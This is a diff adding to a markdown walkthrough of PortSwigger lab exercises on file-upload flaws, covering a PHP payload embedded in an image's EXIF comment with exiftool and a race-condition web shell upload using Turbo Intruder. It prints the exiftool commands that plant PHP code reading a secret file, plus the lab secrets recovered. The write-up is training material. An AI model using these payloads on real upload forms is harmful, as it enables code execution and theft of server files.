@@ -481,20 +481,180 @@
   - Submit this secret using the button provided in the lab banner.
   - You can log in to your own account using the following credentials: `wiener : peter`
 
+**(a)** Create a PHP file
+
+- Open a Terminal 
+
+- Execute the command : `exiftool Screenshot360.png`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/a3c9b337-5dfa-4def-9178-e739166e491a)
+
+**(b)** Create a Comment
+
+- Execute the command : `exiftool -comment="test" Screenshot360.png`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/b179158f-b23b-4653-b93c-6331235f96f3)
+
+- Check 
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/4f812240-2b86-463e-b2eb-9071948c7065)
+
+**(c)** Update PHP File
+
+- Execute the command : `exiftool -comment="<?php echo ' LOOK HERE ' . file_get_contents('/home/carlos/secret') . ' THE SECRET IS TO THE LEFT '; ?>" Screenshot360.png`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/303351a3-9549-48bf-a522-62ac8e4ad5ae)
+
+- Check
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/728732d3-4a6d-45be-904a-cfcfb276bc3e)
+
+**(d)** Create an Image File
+
+- Execute the Command : `exiftool -comment="<?php echo ' LOOK HERE ' . file_get_contents('/home/carlos/secret') . ' THE SECRET IS TO THE LEFT '; ?>" Screenshot360.png -O myexploit.php`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/58d425c1-012a-4b83-ad8b-b40b78f133db)
+
+- Check
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/b930cec3-e4d6-45d3-8ddd-5e6c54be4982)
+
+**(e)** Burp Suite Website
+
+- Now, Go to Burp suites Default Website and Try Uploading a file for the Image
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/5cd38cf1-2543-41e1-bb55-79560ab9f1fa)
+
+> We can Observe that `myexploit.php` is also being considered.
+
+- Upload it 
+
+![Screenshot 2024-02-11 144313](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/ae532ea2-1811-4787-a51b-c575dd236405)
+
+- Click : Go back to the **Home Page**
+
+**(f)** Burp Suite Proxy History
+
+- Click on the `GET` Method - `/files/avatars/myexploit.php`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/b7f6c62d-9858-45e5-abc6-a21afde1bee0)
+
+- We can observe the **Secret Code of Carlos** is **printed** in the `Response`
+
+  - `a80u728JJChFUvKP4YH6FoQNvHGrbx8R`
+
+**(g)** Go to the Website
+
+- Submit Solution : `a80u728JJChFUvKP4YH6FoQNvHGrbx8R`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/a5933c16-8063-4ec1-9ec1-0ea13f912991)
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/891a20c1-d4fd-4f7e-95fc-5eadd6f58586)
+
+> SOLVED
 
 
 
+***
+
+# LAB - 7
+
+## Web shell upload via race condition
+
+- About
+
+  -  This lab contains a vulnerable image upload function. 
+  - Although it performs robust validation on any files that are uploaded, it is possible to bypass this validation entirely by exploiting a race condition in the way it processes them.
+  - To solve the lab, upload a basic PHP web shell, then use it to exfiltrate the contents of the file > /home/carlos/secret. 
+  - Submit this secret using the button provided in the lab banner.
+  - You can log in to your own account using the following credentials: `wiener : peter` 
+
+**(a)** Login 
+
+  - `wiener : peter`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/d25bd706-6250-44da-a0de-726a29498d40)
+
+- After Logging-IN
+
+  - **Intercept** it
+
+  - **Upload** the Picture
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/fb94111d-43dc-4f1d-b423-735324827c74)
+
+- After **Uploading**, you'll get a page.
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/80277d35-6775-4bf8-9b93-10338f2772c8)
+
+- Now, Click **Back to My Account**
+
+  - You can observe that the Pic is **Updated**
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/443d0474-72ab-48a2-8bfe-85e812648f10)
+
+**(b)** Proxy History
+
+- `GET` Method
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/9112a361-51ac-48f1-88cb-45ba6063cb62)
+
+**(c)** Login
+
+- While Uploading an `IMAGE File`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/f6dc6952-5626-4924-a4b8-cf043f59c8cb)
+
+- While Uploading a `NON-IMAGE file`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/9793b282-004a-4f6f-bea7-fe2af32eb3c6)
+
+>Prevents you from uploading files that aren't images.
+
+**(d)** Turbo Intruder
+
+- If it's not already installed, install it from the `Extensions > BApp Store > Turbo Intruder > Insall`
+
+- Now Go to Proxy History 
+- Click on the **POST** Method that contains : `POST /my-account/avatar`
+
+>  `Right Click on it > Extension > Turbo Intruder > Send to Turbo Intruder`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/ee38c781-4d39-4f36-b8bd-6427cc6e31df)
+
+- Page Opens
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/95b6a82d-49b5-4d7c-a316-0aaaed2f616f)
+
+- Modify the code
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/685e8905-446e-4e37-8dcd-10b95d510982)
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/d15667d3-c0f6-4062-b8af-678e255938f0)
 
 
+**(e)** Attack
+
+- On the Bottom of the Turbo Intruder Page, Click : `ATTACK`
+
+> When you Click : `ATTACK`, There will be `6 REQUESTS` with different Status codes.
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/d3075f43-b6f4-4b03-84e6-f63bce5ee9d8)
+
+- **Carlos's Secret** Code : `vvuoumtYLpJVOcdgh0afO8WN1lANJH7O`
+
+**(f)** Website
+
+- Go to the Website and paste the Secret Code
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/60956bd6-d82c-4938-a86c-1f5ffd4df383)
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/9cd54755-a9a6-4673-a02f-bc74e5d167a5)
+
+> SOLVED
 
 
-
-
-
-
-
-
-
+***
 
 
 
